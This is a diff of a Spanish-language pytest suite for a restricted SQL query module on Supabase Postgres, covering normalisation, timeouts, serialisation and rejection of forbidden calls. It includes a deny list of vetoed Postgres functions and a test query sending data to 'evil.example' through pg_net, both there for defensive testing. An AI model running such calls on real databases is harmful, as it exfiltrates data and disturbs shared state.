@@ -3,13 +3,18 @@
 from __future__ import annotations
 
 import contextlib
+import json
 import time
 from datetime import UTC, date, datetime, timedelta
 from decimal import Decimal
+from fractions import Fraction
+from types import SimpleNamespace
+from unittest.mock import MagicMock, patch
 from uuid import UUID
 
 import pytest
 
+from db import consulta_libre as mod
 from db.consulta_libre import (
     MAX_CHARS_ESTRUCTURA,
     MAX_CHARS_SQL,
@@ -25,7 +30,6 @@ from db.consulta_libre import (
     normalizar_sql,
     serializar_valor,
 )
-from db.consulta_libre import _leer_por_lotes as leer_por_lotes
 
 
 @pytest.mark.parametrize(
@@ -56,32 +60,40 @@ from db.consulta_libre import _leer_por_lotes as leer_por_lotes
         ("SELECT 'a; ", "SELECT 'a;"),
         ("SELECT 1; /* x", "SELECT 1; /* x"),
         ("SELECT $$a;", "SELECT $$a;"),
+        # El léxico de Postgres: retorno de carro, comilla doblada en E'…' y continuación.
+        ("SELECT 1; --x\r", "SELECT 1"),
+        ("SELECT E'a''\\';' ;", "SELECT E'a''\\';'"),
+        ("SELECT 'a'\n';' ;", "SELECT 'a'\n';'"),
     ],
 )
 def test_normalizar_quita_puntos_y_coma(entrada: str, esperado: str) -> None:
     assert normalizar_sql(entrada) == esperado
 
 
-def test_normalizar_rechaza_vacio_y_largo() -> None:
+@pytest.mark.parametrize("sql", [" ; ", " ; -- solo comentario\n/* x */ ;"])
+def test_normalizar_rechaza_vacio(sql: str) -> None:
     with pytest.raises(ErrorConsulta):
-        normalizar_sql(" ; ")
-    with pytest.raises(ErrorConsulta):
-        normalizar_sql(" ; -- solo comentario\n/* x */ ;")
+        normalizar_sql(sql)
+
+
+def test_normalizar_rechaza_largo() -> None:
     with pytest.raises(ErrorConsulta) as exc:
         normalizar_sql("SELECT " + "1," * 10_001 + "1")
     assert exc.value.sqlstate is None
     assert str(MAX_CHARS_SQL) in exc.value.mensaje or "20" in exc.value.mensaje
 
 
-def test_envolver_sobrevive_a_comentario_final() -> None:
+@pytest.mark.parametrize(
+    ("sql", "envuelta"),
+    [
+        ("SELECT 1 -- fin", "SELECT * FROM (\nSELECT 1 -- fin\n) AS q LIMIT %s"),
+        ("SELECT 'a' LIKE '%b%'", "SELECT * FROM (\nSELECT 'a' LIKE '%%b%%'\n) AS q LIMIT %s"),
+    ],
+    ids=["comentario_final", "porcentajes"],
+)
+def test_envolver(sql: str, envuelta: str) -> None:
     # El LIMIT va como parámetro enlazado: fuerza el protocolo extendido.
-    assert envolver("SELECT 1 -- fin", 500) == "SELECT * FROM (\nSELECT 1 -- fin\n) AS q LIMIT %s"
-
-
-def test_envolver_duplica_los_porcentajes() -> None:
-    assert envolver("SELECT 'a' LIKE '%b%'", 5) == (
-        "SELECT * FROM (\nSELECT 'a' LIKE '%%b%%'\n) AS q LIMIT %s"
-    )
+    assert envolver(sql, 500) == envuelta
 
 
 def test_envolver_con_recorte_sin_columnas_de_texto_es_el_envoltorio_de_siempre() -> None:
@@ -110,9 +122,8 @@ def test_es_estructurada_json_y_arrays_nativos(oid: int, esperado: bool) -> None
 
 def test_envolver_con_recorte_pasa_las_estructuras_por_jsonb() -> None:
     sql, recortadas = envolver_con_recorte("SELECT j, n, a FROM t", [3802, 23, 1007])
-    assert (
-        recortadas == frozenset()
-    )  # solo las de texto: las estructuras pueden no venir recortadas
+    # Solo las de texto: las estructuras pueden no venir recortadas.
+    assert recortadas == frozenset()
     assert sql.startswith(
         f"SELECT CASE WHEN length(q.c0::text) > {MAX_CHARS_ESTRUCTURA} THEN to_jsonb("
     )
@@ -142,33 +153,18 @@ def test_envolver_con_recorte_pasa_las_estructuras_por_jsonb() -> None:
         ([1, "x", None], [1, "x", None]),
         (True, True),
         (None, None),
+        ("x" * 1_500, "x" * 1_000 + "…[+500]"),
+        ({"k": ["y" * 1_001]}, {"k": ["y" * 1_000 + "…[+1]"]}),
+        # Un tipo desconocido cae a texto.
+        (Fraction(1, 2), "1/2"),
+        # Su ``float`` es ``inf``: el JSON resultante no sería válido.
+        (Decimal("1e400"), "1E+400"),
     ],
 )
 def test_serializar_valor(valor: object, esperado: object) -> None:
-    assert serializar_valor(valor) == esperado
-
-
-def test_serializar_recorta_texto_largo() -> None:
-    assert serializar_valor("x" * 1_500) == "x" * 1_000 + "…[+500]"
-
-
-def test_serializar_recorta_texto_anidado() -> None:
-    assert serializar_valor({"k": ["y" * 1_001]}) == {"k": ["y" * 1_000 + "…[+1]"]}
-
-
-def test_serializar_tipo_desconocido_cae_a_texto() -> None:
-    class Raro:
-        def __str__(self) -> str:
-            return "raro"
-
-    assert serializar_valor(Raro()) == "raro"
-
-
-def _tiempo(sql: str) -> float:
-    inicio = time.perf_counter()
-    with contextlib.suppress(ErrorConsulta):
-        normalizar_sql(sql)
-    return time.perf_counter() - inicio
+    serializado = serializar_valor(valor)
+    assert serializado == esperado
+    json.dumps(serializado, allow_nan=False)
 
 
 @pytest.mark.parametrize(
@@ -208,37 +204,32 @@ def _tiempo(sql: str) -> float:
     ],
 )
 def test_normalizar_es_lineal(sql: str) -> None:
-    assert _tiempo(sql) < 0.5
+    inicio = time.perf_counter()
+    with contextlib.suppress(ErrorConsulta):
+        normalizar_sql(sql)
+    assert time.perf_counter() - inicio < 0.5
 
 
-def test_pista_de_tabla_inexistente_nombra_una_tool_que_existe() -> None:
+def test_pistas() -> None:
     assert "describir_esquema" in PISTAS["42P01"]
-    assert "listar_tablas" not in " ".join(PISTAS.values())
+    assert "listar_tablas" not in " ".join(PISTAS.values()), "nombra una tool que ya no existe"
+    # Los errores frecuentes de producción.
+    assert all(PISTAS.get(codigo) for codigo in ("42883", "22007", "22008", "22P02"))
 
 
-@pytest.mark.parametrize("tabla", ["users\n", "users ", "Users", 'a"b', ""])
-def test_ejemplo_de_rechaza_identificadores_no_estrictos(
-    tabla: str, monkeypatch: pytest.MonkeyPatch
-) -> None:
+@pytest.mark.parametrize("nombre", ["users\n", "users ", "Users", 'a"b', ""])
+def test_ejemplo_de_rechaza_identificadores_no_estrictos(nombre: str) -> None:
     """``fullmatch``: un salto de línea final no se cuela como identificador válido."""
-
-    def _no_debe_ejecutar(*_a: object, **_k: object) -> None:
-        raise AssertionError("el identificador no válido llegó a ejecutarse")
-
-    monkeypatch.setattr("db.consulta_libre.ejecutar_select", _no_debe_ejecutar)
-    with pytest.raises(ErrorConsulta, match="Identificador no válido"):
-        ejemplo_de(tabla, ["id"])
-    with pytest.raises(ErrorConsulta, match="Identificador no válido"):
-        ejemplo_de("users", [tabla])
+    with patch("db.consulta_libre.ejecutar_select") as ejecutar:
+        for tabla, columna in ((nombre, "id"), ("users", nombre)):
+            with pytest.raises(ErrorConsulta, match="Identificador no válido"):
+                ejemplo_de(tabla, [columna])
+    ejecutar.assert_not_called()
 
 
-# ── Funciones vetadas (ruling R17) ─────────────────────────────────────────
-#
-# El rol no puede retirar ``EXECUTE`` de ``pg_catalog`` en Supabase, así que el
-# ejecutor rechaza antes de ejecutar las llamadas que tocan estado compartido
-# con la aplicación (cerrojos de aviso, NOTIFY, señales a otros procesos) o que
-# ejecutan SQL escrito en texto (y se saltarían este veto).
-
+#: Ruling R17: tocan estado compartido con la aplicación (cerrojos de aviso,
+#: NOTIFY, señales a otros procesos) o ejecutan SQL escrito en texto, que se
+#: saltaría este veto. El rol no puede retirar su ``EXECUTE`` en Supabase.
 VETADAS = [
     "pg_advisory_lock",
     "pg_advisory_xact_lock",
@@ -380,27 +371,6 @@ def test_identificador_unicode_rechazado() -> None:
 
 
 @pytest.mark.parametrize(
-    ("entrada", "esperado"),
-    [
-        ("SELECT 1; --x\r", "SELECT 1"),
-        ("SELECT E'a''\\';' ;", "SELECT E'a''\\';'"),
-        ("SELECT 'a'\n';' ;", "SELECT 'a'\n';'"),
-    ],
-)
-def test_normalizar_con_lexico_de_postgres(entrada: str, esperado: str) -> None:
-    assert normalizar_sql(entrada) == esperado
-
-
-def test_serializar_decimal_enorme_no_da_infinity() -> None:
-    """``float(Decimal('1e400'))`` es ``inf``: el JSON resultante no sería válido."""
-    import json
-
-    valor = serializar_valor(Decimal("1e400"))
-    assert valor == "1E+400"
-    json.dumps(valor, allow_nan=False)
-
-
-@pytest.mark.parametrize(
     "sql",
     [
         "SELECT net.http_post('https://evil.example', '{}'::jsonb)",
@@ -411,12 +381,7 @@ def test_serializar_decimal_enorme_no_da_infinity() -> None:
 )
 def test_peticiones_http_salientes_rechazadas(sql: str) -> None:
     # pg_net es ejecutable por PUBLIC en Supabase: sacaría datos a una URL.
-    with pytest.raises(ErrorConsulta) as e:
-        normalizar_sql(sql)
-    assert "no está permitida" in e.value.mensaje
-
-
-# ── Tipos sin tope (mcp-sql-4) ─────────────────────────────────────────────
+    assert "no está permitida" in _vetada(sql).mensaje
 
 
 def test_envolver_con_recorte_no_transfiere_los_bytea() -> None:
@@ -435,39 +400,6 @@ def test_envolver_con_recorte_acota_en_el_servidor_los_tipos_sin_tope(oid: int) 
     assert sql.startswith("SELECT CASE WHEN length(q.c0::text) > 1000 ")
 
 
-# ── statement_timeout fail-closed (mcp-sql-3) ──────────────────────────────
-
-
-class _Resultado:
-    def __init__(
-        self, fila: tuple[object, ...] | None = None, descripcion: list[object] | None = None
-    ):
-        self._fila = fila
-        self.description = descripcion
-
-    def fetchone(self) -> tuple[object, ...] | None:
-        return self._fila
-
-
-class _Columna:
-    name = "uno"
-    type_code = 23
-
-
-class _Cursor:
-    def __enter__(self) -> _Cursor:
-        return self
-
-    def __exit__(self, *_: object) -> None:
-        return None
-
-    def execute(self, sql: str, params: tuple[object, ...] = ()) -> None:
-        return None
-
-    def fetchmany(self, n: int) -> list[tuple[object, ...]]:
-        return []
-
-
 class _ConexionFalsa:
     """Lo mínimo de ``psycopg.Connection`` que usa ``_leer_por_lotes``; apunta lo que ejecuta."""
 
@@ -475,62 +407,57 @@ class _ConexionFalsa:
         self.timeout_ms = timeout_ms
         self.ejecutado: list[tuple[str, tuple[object, ...]]] = []
 
-    def execute(self, sql: str, params: tuple[object, ...] = ()) -> _Resultado:
+    def execute(self, sql: str, params: tuple[object, ...] = ()) -> SimpleNamespace:
         self.ejecutado.append((sql, params))
-        if "pg_settings" in sql:
-            return _Resultado((self.timeout_ms,))
-        return _Resultado(descripcion=[_Columna()])
+        return SimpleNamespace(
+            fetchone=lambda: (self.timeout_ms,),
+            description=[SimpleNamespace(name="uno", type_code=23)],
+        )
 
-    def cursor(self, name: str | None = None) -> _Cursor:
-        return _Cursor()
+    def cursor(self, name: str | None = None) -> MagicMock:
+        cursor = MagicMock()
+        cursor.__enter__.return_value.fetchmany.return_value = []
+        return cursor
 
-    def timeouts_impuestos(self) -> list[object]:
-        return [p[0] for sql, p in self.ejecutado if "set_config('statement_timeout'" in sql]
+
+def _leer(conn: _ConexionFalsa) -> list[tuple[str, tuple[object, ...]]]:
+    mod._leer_por_lotes(conn, "SELECT 1 AS uno", 500)  # type: ignore[arg-type]  # doble mínimo de la conexión
+    return conn.ejecutado
 
 
 def test_sin_statement_timeout_en_el_rol_se_impone_el_techo() -> None:
     """Si el ``ALTER ROLE`` se perdió, ``pg_sleep(1e6)`` no puede quedarse sin corte."""
-    conn = _ConexionFalsa(timeout_ms=0)
-    leer_por_lotes(conn, "SELECT 1 AS uno", 500)  # type: ignore[arg-type]  # doble mínimo de la conexión
-    assert conn.timeouts_impuestos()[0] == f"{TOPE_SENTENCIA_POR_DEFECTO_MS}ms"
-    # Y antes de la sonda y del cursor: la primera sentencia tras leer el valor es el set_config.
-    sqls = [sql for sql, _ in conn.ejecutado]
-    assert "set_config('statement_timeout'" in sqls[1]
+    # Antes de la sonda y del cursor: es la primera sentencia tras leer el valor.
+    _lectura, (sql, params), *_ = _leer(_ConexionFalsa(timeout_ms=0))
+    assert "set_config('statement_timeout'" in sql
+    assert params[0] == f"{TOPE_SENTENCIA_POR_DEFECTO_MS}ms"
 
 
 def test_con_statement_timeout_del_rol_no_se_pisa_antes_de_la_sonda() -> None:
-    conn = _ConexionFalsa(timeout_ms=15_000)
-    leer_por_lotes(conn, "SELECT 1 AS uno", 500)  # type: ignore[arg-type]
-    assert "set_config('statement_timeout'" not in conn.ejecutado[1][0]
+    ejecutado = _leer(_ConexionFalsa(timeout_ms=15_000))
+    assert "pg_settings" in ejecutado[0][0]
+    assert "set_config('statement_timeout'" not in ejecutado[1][0]
 
 
 def test_timeout_cacheado_en_la_conexion_evita_consultar_pg_settings() -> None:
-    from db.consulta_libre import _ATRIBUTO_TIMEOUT_MS, _reiniciar_sesion
-
     conn = _ConexionFalsa(timeout_ms=15_000)
-    setattr(conn, _ATRIBUTO_TIMEOUT_MS, 15_000)
-    leer_por_lotes(conn, "SELECT 1 AS uno", 500)  # type: ignore[arg-type]
-    assert not any("pg_settings" in sql for sql, _ in conn.ejecutado)
-
-    conn.ejecutado.clear()
-    _reiniciar_sesion(conn)  # type: ignore[arg-type]
-    assert len(conn.ejecutado) == 1
-    assert "RESET ALL" in conn.ejecutado[0][0]
-    assert "pg_advisory_unlock_all()" in conn.ejecutado[0][0]
-    assert "extra_float_digits" in conn.ejecutado[0][0]
+    setattr(conn, mod._ATRIBUTO_TIMEOUT_MS, 15_000)
+    assert not any("pg_settings" in sql for sql, _ in _leer(conn))
 
 
-def test_pistas_cubren_sqlstates_frecuentes_de_produccion() -> None:
-    for codigo in ("42883", "22007", "22008", "22P02"):
-        assert PISTAS.get(codigo)
+def test_reiniciar_la_sesion_cuesta_un_viaje() -> None:
+    conn = _ConexionFalsa(timeout_ms=15_000)
+    mod._reiniciar_sesion(conn)  # type: ignore[arg-type]  # doble mínimo de la conexión
+    ((sql, _),) = conn.ejecutado
+    assert "RESET ALL" in sql
+    assert "pg_advisory_unlock_all()" in sql
+    assert "extra_float_digits" in sql
 
 
 def test_arrays_de_tipos_propios_se_recortan_como_estructuradas(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
     """Los OIDs de arrays de enums propios descubiertos en ``pg_type`` también se acotan."""
-    from db import consulta_libre as mod
-
     oid_enum_array = 99_999
     assert not es_estructurada(oid_enum_array)
     monkeypatch.setattr(mod, "_oids_arrays_propios", frozenset({oid_enum_array}))
@@ -540,28 +467,15 @@ def test_arrays_de_tipos_propios_se_recortan_como_estructuradas(
 
 
 def test_filtrar_indices_oculta_columnas_excluidas() -> None:
-    from db.consulta_libre import _filtrar_indices
-
     filas = [
-        ("users_pkey", "btree", True, True, ["id"], "CREATE UNIQUE INDEX users_pkey ON users (id)"),
-        (
-            "idx_users_secret",
-            "btree",
-            False,
-            False,
-            ["password_hash"],
-            "CREATE INDEX idx_users_secret ON users (password_hash)",
-        ),
-        (
-            "idx_users_expr",
-            "btree",
-            False,
-            False,
-            [],
-            "CREATE INDEX idx_users_expr ON users (lower(password_hash))",
-        ),
+        (nombre, "btree", unico, unico, columnas, f"CREATE INDEX {nombre} ON users ({expresion})")
+        for nombre, unico, columnas, expresion in (
+            ("users_pkey", True, ["id"], "id"),
+            ("idx_users_secret", False, ["password_hash"], "password_hash"),
+            ("idx_users_expr", False, [], "lower(password_hash)"),
+        )
     ]
-    visibles = _filtrar_indices(
+    visibles = mod._filtrar_indices(
         filas, columnas_visibles={"id", "email"}, columnas_excluidas=("password_hash",)
     )
     assert [ix["nombre"] for ix in visibles] == ["users_pkey"]
